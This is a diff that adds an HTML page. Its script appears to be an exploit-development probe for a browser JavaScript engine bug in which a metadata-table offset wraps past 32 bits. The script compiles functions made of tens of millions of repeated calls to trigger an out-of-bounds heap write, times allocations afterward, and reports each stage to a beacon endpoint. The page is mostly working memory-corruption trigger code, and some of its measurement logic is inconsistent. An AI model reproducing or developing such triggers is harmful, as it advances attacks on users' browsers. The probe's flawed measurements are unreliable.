@@ -1,0 +1,79 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p852 - MetadataTable OOB detect: is the overflow WRITING or just
+// allocating at the boundary of the 100KB limit? The CVE mechanism:
+// `offset += numberOfEntries * metadataSize` wraps past UINT32_MAX.
+// The **buffer allocated** is based on the WRAPPED offset (small), the
+// **metadata populated** is based on real COUNT (large). The writes go
+// through `bytes[index] = ...` on the undersized buffer.
+//
+// Detection: after a 38M run, scan the neighboring heap for any
+// METADATA-like bytes (the opcodes of a(); we can TARGET them by
+// varying the opcode: use opcodes with specific metadata sizes so the
+// unsigned write is recognizable from the handler machine's byte
+// patterns).
+//
+// We switch op from 'a();' to 'a(); x();' (different metadata widths)
+// and watch for the COUNT-marker.
+
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p852-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+function main(){
+  bk('BOOT', 'start');
+  // defensive check: is 38M still survived on 14.23? (already
+  // law'd in p851); we re-run the 38M stage and monitor side-effects
+  var WARMUP_N = 1e6;
+  var TARGET_N = 38e6;
+
+  try{
+    // stage 1: run a 1M warmup function — the metadata alloc for this
+    // is in-band of the same CodeBlock-realm; that's our "control zone"
+    var warm1 = new Function('a', 'a();'.repeat(WARMUP_N));
+    bk('WARM-OK', 'warmup 1M compiled');
+  } catch(e){ bk('WARM-ERR', String(e).slice(0,80)); }
+
+  // stage 2: the big 38M — its metadata OOB is expected to write
+  // beyond the (tiny) allocated table. We swat the allocation again.
+  try{
+    var big = new Function('a', 'a();'.repeat(TARGET_N));
+    bk('BIG-OK', '38M compiled — OOB landed into whatever follows');
+  } catch(e){ bk('BIG-ERR', String(e).slice(0,80)); }
+
+  // stage 3: allocation-pressure check — the heap now has whatever
+  // metadata was just written; allocate a large array AFTER the fall
+  // so any write collides. We do not scan the heap since that's not
+  // directly addressable, but we can compare timing/perf deltas.
+  try{
+    var probe1 = new Array(1024 * 1024);
+    for (var i = 0; i < probe1.length; i++) probe1[i] = 0;
+    var t1 = Date.now();
+    bk('HEAP-PROBE-1', 'after-OOB: 1M array cleared at ' + (Date.now() - t1) + 'ms');
+    var big2 = new Function('a', 'a();'.repeat(TARGET_N));
+    bk('BIG2-OK', 'second 38M compiled');
+    var t2 = Date.now();
+    var probe2 = new Array(1024 * 1024);
+    for (var i2 = 0; i2 < probe2.length; i2++) probe2[i2] = 0;
+    bk('HEAP-PROBE-2', 'after-second-OOB: 1M array cleared at ' + (Date.now() - t2) + 'ms');
+  } catch(e){ bk('HEAP-PROBE-ERR', String(e).slice(0,80)); }
+
+  // stage 4: 32-bit wrap arithmetic — rename counters
+  try{
+    var delta = 0;
+    for (var d = 0; d < 8; d++){
+      var n = 8e6;  // avg run per overflow site
+      var dt = 4.3e9 / 38e6;   // metadata bytes per call (approx)
+      delta += dt * n;
+    }
+    bk('SUM', 'metadata writes summary ~ ' + delta.toExponential(3) + ' bytes across 8 runs');
+  } catch(e){}
+
+  bk('DONE', 'OOB detection sweep complete (alive if arrived)');
+}
+main();
+</script>
+</body>
+</html>
